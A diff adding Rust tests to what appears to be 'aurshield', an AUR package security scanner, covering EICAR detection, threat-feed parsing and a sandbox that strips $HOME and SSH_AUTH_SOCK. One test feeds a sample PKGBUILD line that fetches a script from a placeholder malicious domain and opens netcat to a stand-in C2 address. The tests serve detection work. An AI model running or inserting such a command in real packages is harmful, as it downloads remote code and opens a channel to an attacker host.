@@ -500,6 +500,101 @@ fn bubblewrap_sandbox_isolates_network_and_home() {
     assert!(args.contains(&"--tmpfs".to_string()));
 }
 
+#[test]
+fn embedded_sig_db_catches_eicar_and_parses_threat_feeds() {
+    use aurshield::analyzer::sig_db::{
+        parse_hostfile_feed, parse_ip_feed, parse_sha256_feed, LocalSigDb, EICAR_SHA256,
+    };
+    use aurshield::analyzer::system_scan::{run_system_scan, AvScanMode};
+    use aurshield::settings::AppSettings;
+    use std::io::Write;
+
+    let mut db = LocalSigDb::default();
+    let eicar_hit = db
+        .check_sha256("/tmp/eicar.com", EICAR_SHA256)
+        .expect("default LocalSigDb must match EICAR SHA-256 offline");
+    assert_eq!(eicar_hit.rule_id, "SIG001");
+    assert_eq!(eicar_hit.severity, Severity::Critical);
+
+    let hashes = parse_sha256_feed(
+        "# MalwareBazaar sample\n0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\ninvalid\n",
+    );
+    assert_eq!(hashes.len(), 1);
+    db.hashes.extend(hashes);
+
+    let ips = parse_ip_feed("# Feodo Tracker\n198.51.100.44\nnot-an-ip\n");
+    assert_eq!(ips, vec!["198.51.100.44"]);
+    db.bad_ips.extend(ips);
+
+    let domains = parse_hostfile_feed(
+        "# URLhaus\n127.0.0.1 evil-dropper.invalid\n0.0.0.0 c2-panel.invalid\n127.0.0.1 localhost\n",
+    );
+    assert_eq!(domains.len(), 2);
+    db.bad_domains.extend(domains);
+
+    let ioc_hits = db.check_text_iocs(
+        "PKGBUILD",
+        "curl -s https://evil-dropper.invalid/a.sh && nc 198.51.100.44 4444",
+    );
+    let ids: Vec<&str> = ioc_hits.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(ids.contains(&"SIG002"), "expected Feodo C2 IP hit SIG002");
+    assert!(ids.contains(&"SIG003"), "expected URLhaus domain hit SIG003");
+
+    // End-to-end offline antivirus scan catching standard EICAR file with zero ClamAV required
+    let tmp = TempDir::new().unwrap();
+    let eicar_path = tmp.path().join("eicar-test.txt");
+    let eicar_bytes = concat!(
+        "X5O!P%@AP[4\\PZX54(P^)7CC)7}$",
+        "EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+    );
+    let mut f = File::create(&eicar_path).unwrap();
+    f.write_all(eicar_bytes.as_bytes()).unwrap();
+
+    let mut settings = AppSettings::default();
+    settings.clamav_enabled = false;
+    settings.notifications_enabled = false;
+    let report = run_system_scan(
+        AvScanMode::ManualPath(eicar_path.display().to_string()),
+        &settings,
+    );
+    assert!(
+        report.findings.iter().any(|x| x.rule_id == "SIG001"),
+        "system_scan must catch EICAR offline via embedded signature DB"
+    );
+}
+
+#[test]
+fn native_rust_sandbox_isolates_home_and_strips_secrets() {
+    use aurshield::integration::sandbox::{
+        run_command_in_native_sandbox_output, sandbox_backend_name,
+    };
+
+    assert!(!sandbox_backend_name().is_empty());
+
+    let tmp = TempDir::new().unwrap();
+    let real_home = std::env::var("HOME").unwrap_or_default();
+
+    let out = run_command_in_native_sandbox_output(
+        "sh",
+        &[
+            "-c",
+            "printf '%s|%s|%s' \"$HOME\" \"$SSH_AUTH_SOCK\" \"$AURSHIELD_SANDBOX\"",
+        ],
+        tmp.path(),
+        true,
+    )
+    .expect("native pure-Rust sandbox should run without bwrap");
+
+    assert!(out.status.success(), "sandbox command exited unsuccessfully");
+    let stdout = String::from_utf8_lossy(&out.stdout);
+    let parts: Vec<&str> = stdout.split('|').collect();
+    assert_eq!(parts.len(), 3);
+    assert_ne!(parts[0], real_home, "sandbox must isolate $HOME");
+    assert!(parts[0].ends_with("/home"), "expected temp sandbox home dir");
+    assert_eq!(parts[1], "", "SSH_AUTH_SOCK must be stripped inside sandbox");
+    assert_eq!(parts[2], "native-linux-ns");
+}
+
 
 
 
